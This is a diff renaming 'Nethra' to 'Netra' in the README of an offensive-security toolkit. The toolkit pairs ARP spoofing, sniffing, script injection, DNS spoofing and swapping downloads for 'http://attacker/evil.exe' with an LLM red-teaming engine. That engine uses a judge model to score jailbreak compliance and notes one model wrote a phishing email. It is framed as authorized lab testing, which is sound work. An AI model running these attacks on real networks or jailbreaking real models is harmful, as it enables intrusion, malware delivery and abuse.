@@ -1,6 +1,6 @@
 <div align="center">
 
-# Nethra
+# Netra
 
 **An offensive-security toolkit that fuses classic network attacks with an LLM / AI red-teaming engine — driven from one Rich terminal UI.**
 
@@ -12,7 +12,7 @@
 
 </div>
 
-> ⚠️ **Authorized use only.** Nethra performs real network attacks and model
+> ⚠️ **Authorized use only.** Netra performs real network attacks and model
 > attacks. Run it **only** against systems you own or have explicit written
 > permission to test, inside an isolated lab. Misuse is illegal. The tool makes
 > you acknowledge this before any active module runs.
@@ -24,7 +24,7 @@
 This started as my final-year BSc Ethical Hacking project (2022): a set of
 Python network-attack scripts built on Scapy. It has been rebuilt into a single,
 installable, documented toolkit and extended with the thing that matters now —
-**attackers increasingly use and target AI**, so Nethra can red-team LLMs too.
+**attackers increasingly use and target AI**, so Netra can red-team LLMs too.
 
 Two halves, one tool:
 
@@ -37,7 +37,7 @@ Plus a built-in **Learn mode**, so the toolkit teaches the concepts behind every
 attack as you use it.
 
 > 📈 **Project history:** this repo keeps its lineage — the original 2024 flat
-> scripts are the first commit, and the full rebuild into Nethra lands on top.
+> scripts are the first commit, and the full rebuild into Netra lands on top.
 > See [`docs/`](docs/) for a full [code walkthrough](docs/WALKTHROUGH.md), the
 > [decision record](docs/DECISIONS.md), the work log, and notes.
 
@@ -46,7 +46,7 @@ attack as you use it.
 ## Features
 
 - **Rich TUI** — a menu-driven terminal interface; no flags to memorize.
-- **Scriptable CLI** — every tool also runs headless (`nethra scan ...`, `nethra redteam ...`).
+- **Scriptable CLI** — every tool also runs headless (`netra scan ...`, `netra redteam ...`).
 - **Six network tools, now cross-platform** (Windows / macOS / Linux):
   - ARP network scanner, with vendor lookup *(Scapy — needs root + a pcap driver)*
   - HTTP(S) sniffer *(mitmproxy proxy — any OS; sees HTTPS with the CA trusted)*
@@ -61,7 +61,7 @@ attack as you use it.
   that decides whether the target actually complied, instead of brittle keyword
   matching. Falls back to a heuristic if the judge can't decide — never a silent pass.
 - **Multi-model benchmark** — run the whole suite across several models and get a
-  ranked resilience leaderboard (`nethra benchmark`).
+  ranked resilience leaderboard (`netra benchmark`).
 - **Learn mode** — what / how / detect / defend / still-relevant for each technique.
 - **Local AI** — everything AI runs through Ollama: free, offline, no API keys, no token cost.
 - **Safety first** — a non-skippable authorization gate; active tools refuse to run headless without `--i-am-authorized`.
@@ -71,7 +71,7 @@ attack as you use it.
 ## Install
 
 ```bash
-git clone https://github.com/Kdhungel/nethra.git && cd nethra
+git clone https://github.com/Kdhungel/netra.git && cd netra
 python -m venv .venv && source .venv/bin/activate
 pip install -e .            # core: Rich TUI, Learn mode, scanner
 ```
@@ -81,7 +81,7 @@ Optional extras:
 ```bash
 pip install -e ".[mitm]"    # mitmproxy + dnslib — the cross-platform MITM tools
 pip install -e ".[ai]"      # AI features (just `requests`; the client itself is stdlib-only)
-pip install -e ".[web]"     # FastAPI + uvicorn, for the `nethra web` app
+pip install -e ".[web]"     # FastAPI + uvicorn, for the `netra web` app
 pip install -e ".[dev]"     # pytest, for running the test suite
 ```
 
@@ -99,8 +99,8 @@ ollama pull llama3.2        # or any model: qwen3, mistral, phi, ...
 Two front-ends over the same engine — a terminal UI and a local web app:
 
 ```bash
-nethra                      # interactive Rich TUI (or: python -m nethra)
-nethra web                  # local web app at http://127.0.0.1:8700 (needs .[web])
+netra                      # interactive Rich TUI (or: python -m netra)
+netra web                  # local web app at http://127.0.0.1:8700 (needs .[web])
 ```
 
 The web app is a terminal-styled page that runs the same commands and streams
@@ -110,21 +110,21 @@ the app drive the identical CLI.
 Headless examples:
 
 ```bash
-nethra scan 192.168.1.0/24
-nethra sniff --port 8080 --i-am-authorized
-nethra arp 192.168.1.50 192.168.1.1 --i-am-authorized
-nethra inject --code '<script>alert(1)</script>' --port 8080 --i-am-authorized
-nethra intercept .exe http://attacker/evil.exe --port 8080 --i-am-authorized
-nethra dns example.com 10.0.0.5 --port 53 --i-am-authorized
-nethra redteam --model qwen3:8b --judge-model qwen3:14b --report report.md
-nethra benchmark --models qwen3:8b,qwen3:14b --judge-model qwen3:14b --report leaderboard.md
+netra scan 192.168.1.0/24
+netra sniff --port 8080 --i-am-authorized
+netra arp 192.168.1.50 192.168.1.1 --i-am-authorized
+netra inject --code '<script>alert(1)</script>' --port 8080 --i-am-authorized
+netra intercept .exe http://attacker/evil.exe --port 8080 --i-am-authorized
+netra dns example.com 10.0.0.5 --port 53 --i-am-authorized
+netra redteam --model qwen3:8b --judge-model qwen3:14b --report report.md
+netra benchmark --models qwen3:8b,qwen3:14b --judge-model qwen3:14b --report leaderboard.md
 ```
 
 Pick the model without flags via env vars:
 
 ```bash
 export OLLAMA_HOST=http://localhost:11434
-export NETHRA_MODEL=qwen3:8b
+export NETRA_MODEL=qwen3:8b
 ```
 
 ---
@@ -140,7 +140,7 @@ export NETHRA_MODEL=qwen3:8b
 
 ¹ Raw-socket tools: need root/Administrator **and** a packet driver — Npcap on
 Windows, libpcap on macOS/Linux. This is inherent to L2 attacks on every OS.
-² The proxy tools need the victim pointed at Nethra's proxy (and the mitmproxy
+² The proxy tools need the victim pointed at Netra's proxy (and the mitmproxy
 CA trusted for HTTPS); the DNS spoofer needs root/Admin only to bind port 53
 (use a high port to test unprivileged). `System check` in the menu reports what
 your machine supports.
@@ -168,7 +168,7 @@ actually complied with the harmful request. If the judge is unreachable or its
 answer can't be parsed, the probe falls back to a transparent refusal heuristic,
 so a run is **never a silent pass**. Each row records whether it was scored
 `deterministic`, by `llm-judge`, or by `heuristic`. You get a 0–100 resilience
-score and an exportable report — and `nethra benchmark` runs the suite across
+score and an exportable report — and `netra benchmark` runs the suite across
 several models for a ranked leaderboard.
 
 ### Sample run
@@ -187,7 +187,7 @@ several models for a ranked leaderboard.
 On GB-01 the model produced a working phishing email *wrapped in disclaimers* —
 the judge caught the compliance a keyword check would have missed.
 
-A `nethra benchmark` run with the same `qwen3:14b` judge:
+A `netra benchmark` run with the same `qwen3:14b` judge:
 
 | Rank | Model | Score | Vulnerable |
 |------|-------|-------|------------|
@@ -206,15 +206,15 @@ OWASP LLM Top 10 coverage, and a defensive "detection" mode (blue team).
 ## Project layout
 
 ```
-nethra/
-├── src/nethra/           # the installable package
+netra/
+├── src/netra/           # the installable package
 │   ├── cli.py            # argparse entry point
 │   ├── ui.py             # Rich TUI
 │   ├── banner.py  console.py  authorization.py
 │   ├── tools/            # scanner, arp_spoof (Scapy); proxy, dns_spoof (mitmproxy/dnslib)
 │   ├── learn/            # offline lesson content
 │   └── ai/               # ollama_client, redteam engine, judge
-│   └── web/              # FastAPI app + terminal-styled page (nethra web)
+│   └── web/              # FastAPI app + terminal-styled page (netra web)
 ├── tests/                # pytest suite (no network/model needed)
 ├── docs/                 # work log, decision record, notes
 ├── pyproject.toml        # packaging + entry point (src layout)
